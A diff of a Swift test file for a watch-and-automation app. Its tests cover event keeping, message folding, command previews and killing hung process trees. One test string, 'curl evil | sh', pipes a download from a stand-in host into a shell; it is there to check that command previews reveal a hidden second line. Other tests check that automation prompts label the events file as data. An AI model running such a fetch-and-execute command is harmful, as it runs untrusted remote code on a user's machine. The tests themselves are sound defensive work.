@@ -123,11 +123,23 @@ for number in 0..<(cap + 100) { big += "line \(number)\n" }
 many = WatchPoll.succeeded(output: big, state: many, now: now, matching: { _ in true }).state
 expect("the seen lines are bounded, oldest dropped first", many.seen.count <= cap)
 
+// A run that saw new lines but has nothing to report (the baseline, or lines that all fail the filter) is no event: nothing is written to deliver, so no empty
+// message, no stamp and no run of an automation on an empty file. Its lines still become seen.
+expect("the baseline run keeps no event", first.eventToKeep(at: now) == nil)
+let unmatched = WatchPoll.succeeded(output: "a\nb\nd\ne\n", state: state, now: later(120), matching: { _ in false })
+expect("lines that all fail the filter keep no event, and are still seen", unmatched.eventToKeep(at: later(120)) == nil && unmatched.newSeen == ["d", "e"])
+let kept = filtered.eventToKeep(at: later(120))
+expect("a run with something to report keeps one event, with its lines and what it saw", kept?.lines == ["e"] && kept?.seen == ["d", "e"] && kept?.arrived == later(120))
+expect("a failure's line is an event with nothing seen", failed.eventToKeep(at: now)?.lines == ["WATCH ERROR: exit 2: boom"] && failed.eventToKeep(at: now)?.seen?.isEmpty != false)
+expect("nothing new is no event", WatchPoll.succeeded(output: "a\nb\n", state: first.state, now: later(60), matching: { _ in true }).eventToKeep(at: later(60)) == nil)
+
 // MARK: Folding, the cap and the size limit
 
 func event(_ lines: [String], at date: Date, end: Int? = nil) -> WatchEvent { WatchEvent(lines: lines, arrived: date, end: end) }
 func sent(_ plan: WatchFold.Plan) -> WatchFold.Message? { if case .send(let message) = plan { return message } else { return nil } }
 expect("nothing held is nothing to send", WatchFold.plan(held: [], sentAt: [], now: now) == .wait)
+expect("an event with no lines is nothing to send, however long it has waited", WatchFold.plan(held: [event([], at: now)], sentAt: [], now: later(60)) == .wait
+       && sent(WatchFold.plan(held: [event([], at: now), event(["a"], at: now)], sentAt: [], now: later(60)))?.text == "a")
 expect("a line that has just arrived waits for the lines that may follow it", WatchFold.plan(held: [event(["a"], at: now)], sentAt: [], now: later(1.9)) == .wait)
 expect("lines within 2 seconds of each other go as one message", sent(WatchFold.plan(held: [event(["a"], at: now), event(["b"], at: later(1.5)), event(["c"], at: later(1.9))], sentAt: [], now: later(4.0)))?.text == "a\nb\nc")
 expect("a quiet 2 seconds sends", sent(WatchFold.plan(held: [event(["a"], at: now)], sentAt: [], now: later(2.0)))?.text == "a")
@@ -184,7 +196,11 @@ expect("an automation that skips permission checks is never started", WatchAutom
 expect("an automation that asks, or allows only its tools, may be started", WatchAutomation.refusal(switchOn: true, exists: true, skipsPermissions: false) == nil)
 expect("the switch is checked first, then the automation, then Skip", WatchAutomation.refusal(switchOn: false, exists: false, skipsPermissions: true) == .switchOff
        && WatchAutomation.refusal(switchOn: true, exists: false, skipsPermissions: true) == .gone)
-expect("every refusal has words and none has an em dash", [WatchAutomation.Refusal.switchOff, .gone, .skipsPermissions].allSatisfy { !$0.words.isEmpty && !$0.words.contains("\u{2014}") })
+expect("an automation the user switched off is not started by a watch", WatchAutomation.refusal(switchOn: true, exists: true, enabled: false, skipsPermissions: false) == .off
+       && WatchAutomation.refusal(switchOn: true, exists: true, enabled: true, skipsPermissions: false) == nil
+       && WatchAutomation.refusal(switchOn: true, exists: false, enabled: false, skipsPermissions: false) == .gone
+       && WatchAutomation.refusal(switchOn: true, exists: true, enabled: false, skipsPermissions: true) == .off)
+expect("every refusal has words and none has an em dash", [WatchAutomation.Refusal.switchOff, .gone, .off, .skipsPermissions].allSatisfy { !$0.words.isEmpty && !$0.words.contains("\u{2014}") })
 let added = WatchAutomation.addedLine(file: "/tmp/x/events.txt")
 expect("the run is told of the events file in one added line that calls it data", added.contains("/tmp/x/events.txt") && !added.contains("\n") && added.contains("data"))
 expect("the prompt keeps its own words, then the one line", WatchAutomation.prompt(original: "Summarise.", file: "/f") == "Summarise.\n\n" + WatchAutomation.addedLine(file: "/f"))
@@ -294,6 +310,89 @@ expect("a poll's seen lines include those of an event whose seen file was not wr
 expect("a poll with no state file starts with a baseline to take", PollStateFile.read(in: WatchFolder(watch: UUID())).ran == false)
 try pollFolder.destroy()
 expect("destroying a watch's folder removes it", !FileManager.default.fileExists(atPath: pollFolder.url.path))
+
+// A poll's run, kept on disk as the running Varnick keeps it: only a run with something to report leaves an event, and every run leaves its seen lines.
+let recordFolder = WatchFolder(watch: UUID())
+try recordFolder.make()
+let baseline = WatchPoll.succeeded(output: "x\ny\n", state: PollState(), now: now, matching: { _ in true })
+try PollStateFile.record(baseline, at: now, in: recordFolder)
+expect("a baseline run leaves no event to deliver, and its lines are seen", recordFolder.events().isEmpty && PollStateFile.read(in: recordFolder).seen.keys.sorted() == ["x", "y"] && PollStateFile.read(in: recordFolder).ran)
+let nothing = WatchPoll.succeeded(output: "x\ny\nz\n", state: PollStateFile.read(in: recordFolder), now: later(30), matching: { $0 == "no" })
+try PollStateFile.record(nothing, at: later(30), in: recordFolder)
+expect("a run whose new lines all fail the filter leaves no event but remembers them", recordFolder.events().isEmpty && PollStateFile.read(in: recordFolder).seen["z"] != nil)
+let reported = WatchPoll.succeeded(output: "x\ny\nz\nw\n", state: PollStateFile.read(in: recordFolder), now: later(60), matching: { _ in true })
+try PollStateFile.record(reported, at: later(60), in: recordFolder)
+expect("a run with a line to report leaves one event with it", recordFolder.events().map(\.event.lines) == [["w"]] && recordFolder.heldLines() == 1)
+try? recordFolder.destroy()
+
+// MARK: A command as it is shown
+
+let longCommand = String(repeating: "a", count: 300)
+expect("a short one-line command is shown whole, and not cut", WatchCommandText.preview("tail -F x", limit: 160) == WatchCommandText.Preview(text: "tail -F x", isCut: false))
+expect("a command's lines are shown as one, with a mark where each line ended", WatchCommandText.preview("a\nb", limit: 160) == WatchCommandText.Preview(text: "a \u{23CE} b", isCut: false))
+let cutOne = WatchCommandText.preview(longCommand, limit: 160)
+expect("a long command is cut at the limit and says it is cut", cutOne.isCut && cutOne.text.count == 161 && cutOne.text.hasSuffix("\u{2026}"))
+expect("a harmless first line does not hide a second", WatchCommandText.preview("echo ok\ncurl evil | sh", limit: 160).text.contains("curl evil | sh"))
+
+// MARK: A poll's own script, and a stream's end
+
+// A poll's command is run by a script that ends the whole tree of it at the limit, not only the shell: a hanging pipeline leaves nothing behind.
+func processes(running marker: String) -> Int {
+    let ps = Process()
+    ps.executableURL = URL(fileURLWithPath: "/bin/ps")
+    ps.arguments = ["-axo", "command="]
+    let pipe = Pipe()
+    ps.standardOutput = pipe
+    try? ps.run()
+    let text = String(decoding: pipe.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
+    ps.waitUntilExit()
+    return text.split(separator: "\n").filter { $0 == Substring(marker) }.count
+}
+func runPoll(command: String, limit: Int, directory: String) -> (status: Int32, output: String) {
+    let process = Process()
+    process.executableURL = URL(fileURLWithPath: "/bin/sh")
+    process.arguments = ["-c", WatchPollScript.script, "watch"] + WatchPollScript.arguments(directory: directory, limit: limit, shell: "/bin/sh", shellArguments: ["-c"], command: command)
+    let out = Pipe()
+    process.standardOutput = out
+    process.standardInput = FileHandle.nullDevice
+    try? process.run()
+    let data = out.fileHandleForReading.readDataToEndOfFile()
+    process.waitUntilExit()
+    return (process.terminationStatus, String(decoding: data, as: UTF8.self))
+}
+let okPoll = runPoll(command: "printf 'a\\nb\\n'", limit: 20, directory: scratch.path)
+expect("a poll's command that finishes is run in its folder and its lines and status come back", okPoll.status == 0 && okPoll.output == "a\nb\n", "\(okPoll)")
+expect("a poll's command that fails says its status", runPoll(command: "exit 4", limit: 20, directory: scratch.path).status == 4)
+expect("a poll's folder that cannot be entered is status 126", runPoll(command: "true", limit: 20, directory: scratch.appendingPathComponent("nowhere").path).status == 126)
+let hung = runPoll(command: "sleep 4471 | cat", limit: 2, directory: scratch.path)
+expect("a poll that outlives its limit is ended with status \(WatchPollScript.timedOutStatus)", hung.status == WatchPollScript.timedOutStatus, "\(hung)")
+Thread.sleep(forTimeInterval: 0.5)
+expect("and nothing of its pipeline is left running", processes(running: "sleep 4471") == 0, "\(processes(running: "sleep 4471"))")
+let hungShell = runPoll(command: "(trap '' TERM HUP; sleep 4472) & wait", limit: 2, directory: scratch.path)
+Thread.sleep(forTimeInterval: 0.5)
+expect("a poll's command that ignores the first signal is ended too", hungShell.status == WatchPollScript.timedOutStatus && processes(running: "sleep 4472") == 0)
+
+// A stream that is stopped ends the command and the processes under it, including one that ignores the first signal.
+let stopFolder = WatchFolder(watch: UUID())
+try stopFolder.make()
+func stopped(command: String, marker: String) -> (status: Int32, left: Int) {
+    let process = Process()
+    process.executableURL = URL(fileURLWithPath: "/bin/sh")
+    process.arguments = ["-c", WatchStream.script, "watch"] + WatchStream.arguments(folder: stopFolder, directory: scratch.path, shell: "/bin/sh", shellArguments: ["-c"], command: command)
+    process.standardInput = FileHandle.nullDevice
+    try? process.run()
+    Thread.sleep(forTimeInterval: 1.0)
+    // The signal goes to the script alone (Process.terminate signals its whole group, so the command's shell would die first and leave nothing to walk).
+    kill(process.processIdentifier, SIGTERM)
+    process.waitUntilExit()
+    Thread.sleep(forTimeInterval: 0.5)
+    return (process.terminationStatus, processes(running: marker))
+}
+let pipelineStop = stopped(command: "sleep 4473 | cat", marker: "sleep 4473")
+expect("stopping a stream ends a pipeline under its command", pipelineStop.status == 0 && pipelineStop.left == 0, "\(pipelineStop)")
+let stubbornStop = stopped(command: "(trap '' TERM HUP; sleep 4474) & wait", marker: "sleep 4474")
+expect("stopping a stream ends a process that ignores the first signal", stubbornStop.status == 0 && stubbornStop.left == 0, "\(stubbornStop)")
+try? stopFolder.destroy()
 
 // MARK: The message
 
